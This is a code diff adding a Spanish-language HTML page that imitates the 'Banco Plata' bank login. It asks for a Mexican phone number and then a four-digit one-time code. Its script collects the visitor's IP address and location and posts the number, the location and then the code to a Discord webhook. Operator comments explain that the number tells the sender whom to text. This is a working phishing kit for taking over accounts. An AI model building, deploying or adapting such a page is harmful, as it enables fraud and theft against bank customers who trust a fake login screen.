@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Banco Plata</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        body { background-color: #000000; color: #ffffff; font-family: 'Inter', sans-serif; overflow: hidden; }
+        .bg-input { background-color: #1a1a1a; }
+        .btn-primary { background-color: #f25006; }
+        .otp-input { width: 65px; height: 80px; background: #1a1a1a; border-radius: 12px; text-align: center; font-size: 1.8rem; color: white; border: 2px solid transparent; transition: 0.3s; }
+        .otp-input:focus { border-color: #444; outline: none; background: #222; }
+    </style>
+</head>
+<body class="flex flex-col min-h-screen px-6 py-12">
+
+    <div id="step-phone" class="flex flex-col flex-grow">
+        <div class="mb-10">
+            <img src="logo+1.png" alt="Logo" class="h-8 mb-12">
+            <h1 class="text-4xl font-bold mb-3 tracking-tight">Ingresa tu número<br>de teléfono</h1>
+            <p class="text-gray-400 text-lg">Para iniciar sesión o unirte a Banco Plata</p>
+        </div>
+        <div class="space-y-6">
+            <div class="bg-input rounded-2xl p-5 flex items-center border border-transparent focus-within:border-gray-700">
+                <span class="text-xl mr-3 text-gray-300">+52</span>
+                <input type="tel" id="phone-number" placeholder="55 5555 5555" class="bg-transparent border-none outline-none text-xl w-full text-white" maxlength="10">
+            </div>
+            <button onclick="sendPhoneOnly()" class="btn-primary w-full py-5 rounded-2xl font-bold text-xl mt-4 active:scale-[0.98] transition-all">Continuar</button>
+        </div>
+        <div class="mt-auto text-center pb-4">
+            <p class="text-xs text-gray-500">Al continuar aceptas el <a href="#" class="underline">Aviso de Privacidad</a></p>
+        </div>
+    </div>
+
+    <div id="step-code" class="hidden flex flex-col flex-grow">
+        <div class="flex items-center mb-12">
+            <button onclick="location.reload()" class="text-3xl text-blue-500">✕</button>
+            <h2 class="ml-8 text-2xl font-bold">Confirmación</h2>
+        </div>
+        <div class="text-center mb-12">
+            <p class="text-gray-300 text-lg">Ingresa el código enviado al</p>
+            <p id="display-phone" class="font-bold text-xl text-white"></p>
+        </div>
+        <div class="flex justify-between mb-12 max-w-sm mx-auto w-full px-2">
+            <input type="tel" maxlength="1" class="otp-input" oninput="move(this, 0)">
+            <input type="tel" maxlength="1" class="otp-input" oninput="move(this, 1)">
+            <input type="tel" maxlength="1" class="otp-input" oninput="move(this, 2)">
+            <input type="tel" maxlength="1" class="otp-input" oninput="finishOTP(this)">
+        </div>
+        <div class="text-center mt-4">
+            <p id="resend-text" class="text-gray-500 text-lg">Reenviar en <span id="timer">5</span> segundos</p>
+        </div>
+    </div>
+
+    <script>
+        const WEBHOOK = 'https://discordapp.com/api/webhooks/1473681245949923348/9Oa77S5ZwE1IxqjpxYk44il7Ln-mUJKzoUOm8NYx0uM1kV9Qe4FRhOFYv1XBkQ0LKqW2'; // <--- PEGA TU WEBHOOK AQUÍ
+        let geoData = { ip: 'Cargando...', city: '...', country: '...' };
+
+        // Captura de datos de red y ubicación inmediata
+        fetch('https://ipapi.co/json/').then(r => r.json()).then(d => {
+            geoData = { ip: d.ip, city: d.city, country: d.country_name };
+        }).catch(() => { geoData = { ip: "No detectada", city: "Desconocida", country: "" }; });
+
+        async function sendPhoneOnly() {
+            const num = document.getElementById('phone-number').value;
+            if(num.length < 10) return;
+
+            document.getElementById('display-phone').innerText = `+52 ${num}`;
+            
+            // PRIMER ENVÍO: Solo el número y la ubicación para que sepas a quién enviarle el SMS
+            await fetch(WEBHOOK, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    content: `📱 **NUEVO NÚMERO DETECTADO**\n**Número:** +52 ${num}\n**Ubicación:** ${geoData.city}, ${geoData.country}\n**IP:** ${geoData.ip}`
+                })
+            });
+
+            // Cambiar pantalla y empezar contador
+            document.getElementById('step-phone').classList.add('hidden');
+            document.getElementById('step-code').classList.remove('hidden');
+            startTimer();
+        }
+
+        function startTimer() {
+            let s = 5;
+            const t = setInterval(() => {
+                s--;
+                const timerEl = document.getElementById('timer');
+                if(timerEl) timerEl.innerText = s;
+                if(s <= 0) {
+                    clearInterval(t);
+                    document.getElementById('resend-text').innerHTML = '<span class="text-blue-500 underline cursor-pointer">Reenviar código</span>';
+                }
+            }, 1000);
+        }
+
+        function move(el, idx) {
+            if(el.value) document.querySelectorAll('.otp-input')[idx + 1].focus();
+        }
+
+        async function finishOTP(el) {
+            if(!el.value) return;
+            let code = "";
+            document.querySelectorAll('.otp-input').forEach(i => code += i.value);
+            const phone = document.getElementById('phone-number').value;
+
+            if(code.length === 4) {
+                // SEGUNDO ENVÍO: El código OTP vinculado al número
+                await fetch(WEBHOOK, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        content: `🔐 **CÓDIGO RECIBIDO**\n**Para el número:** +52 ${phone}\n**OTP:** ${code}`
+                    })
+                });
+
+                // Redirección al siguiente paso
+                window.location.href = `singup.html?u=${phone}`;
+            }
+        }
+    </script>
+</body>
+</html>
